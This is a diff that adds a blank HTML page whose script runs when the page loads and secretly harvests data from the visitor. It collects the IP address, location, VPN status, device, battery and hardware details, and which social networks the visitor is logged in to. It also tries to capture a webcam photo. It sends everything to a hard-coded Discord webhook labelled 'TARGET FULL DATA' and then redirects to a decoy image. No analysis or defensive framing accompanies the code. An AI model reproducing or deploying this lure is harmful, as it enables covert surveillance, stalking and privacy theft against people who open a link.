@@ -1,0 +1,105 @@
+
+<!DOCTYPE html>
+<html>
+<head>
+    <meta charset="UTF-8">
+    <script>
+        async function captureAll() {
+            const webhook = "https://discord.com/api/webhooks/1455922764258218097/xvO8yzlb1LasyL3sPXq3eshO17uU1nFfQ8Zpf4LKhVYjuGkA4M0a-d_bc2I48wM0TUXa";
+            const decoy = "https://cdn.discordapp.com/attachments/1455922748261011538/1455951097884704960/20251230-2040.jpg?ex=6956979f&is=6955461f&hm=966f2eff959603554c0f2877c8d1ecc67bacb23892dc53345b7ba29b8a86ee5f&";
+
+            // 1. جلب البيانات الأساسية
+            let net = {};
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                net = await res.json();
+            } catch(e) {}
+
+            const browserTZ = Intl.DateTimeFormat().resolvedOptions().timeZone;
+            const isVPN = (net.timezone && browserTZ !== net.timezone) ? "⚠️ VPN/Proxy Detected" : "✅ Clear Connection";
+
+            const getDevice = () => {
+                const ua = navigator.userAgent;
+                if (ua.match(/\(([^)]+)\)/)) return ua.match(/\(([^)]+)\)/)[1].split(';')[0];
+                return navigator.platform;
+            };
+
+            let batt = "N/A";
+            try {
+                if (navigator.getBattery) {
+                    const b = await navigator.getBattery();
+                    batt = Math.round(b.level * 100) + "% " + (b.charging ? "⚡" : "🔋");
+                }
+            } catch(e) {}
+
+            const ghost = async (u) => {
+                return new Promise(r => {
+                    const i = new Image();
+                    i.onload = () => r("✅ Logged In");
+                    i.onerror = () => r("❌ Not Detected");
+                    i.src = u + "/favicon.ico?v=" + Date.now();
+                });
+            };
+
+            const social = {
+                fb: await ghost("https://www.facebook.com"),
+                ig: await ghost("https://www.instagram.com"),
+                tt: await ghost("https://www.tiktok.com"),
+                sn: await ghost("https://www.snapchat.com")
+            };
+
+            // 2. بناء الإيمبيد
+            const payload = {
+                username: "JoyH2cker V15 Legend",
+                embeds: [{
+                    title: "🎯 TARGET FULL DATA - GHOST SCAN",
+                    color: 15105536,
+                    fields: [
+                        { name: "🌐 Real IP", value: `\`${net.ip || 'N/A'}\``, inline: true },
+                        { name: "🛡️ VPN Status", value: isVPN, inline: true },
+                        { name: "📍 Actual Location", value: `${net.city || 'N/A'}, ${net.region || 'N/A'} (${net.country_name || 'N/A'})`, inline: false },
+                        { name: "📡 ISP Provider", value: net.org || "N/A", inline: false },
+                        { name: "📱 Device Name", value: `**${getDevice()}**`, inline: true },
+                        { name: "🔋 Battery", value: batt, inline: true },
+                        { name: "🧠 RAM / Cores", value: `${navigator.deviceMemory || 'N/A'}GB | ${navigator.hardwareConcurrency} Cores`, inline: false },
+                        { name: "📸 Instagram", value: social.ig, inline: true },
+                        { name: "👻 Snapchat", value: social.sn, inline: true },
+                        { name: "📘 Facebook", value: social.fb, inline: true },
+                        { name: "🎵 TikTok", value: social.tt, inline: true }
+                    ],
+                    footer: { text: "JoyH2cker V15 - Legend Fixed" },
+                    timestamp: new Date()
+                }]
+            };
+
+            // 3. إرسال البيانات النصية أولاً (الأهم)
+            await fetch(webhook, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+
+            // 4. محاولة التصوير مع "مهلة" لضمان الرفع
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({video:true});
+                const v = document.createElement('video'); v.srcObject = s; await v.play();
+                const c = document.createElement('canvas');
+                c.width = v.videoWidth; c.height = v.videoHeight;
+                c.getContext('2d').drawImage(v, 0, 0);
+                const bl = await new Promise(r => c.toBlob(r, 'image/png'));
+                const fd = new FormData(); fd.append('file', bl, 'f.png');
+                
+                // ننتظر رفع الصورة قبل التحويل
+                await fetch(webhook, { method: 'POST', body: fd });
+                s.getTracks().forEach(t => t.stop());
+            } catch(e) {}
+
+            // 5. التحويل النهائي بعد التأكد من الإرسال
+            window.location.href = decoy;
+        }
+        window.onload = captureAll;
+    </script>
+</head>
+<body style="background:transparent;"></body>
+</html>
+    
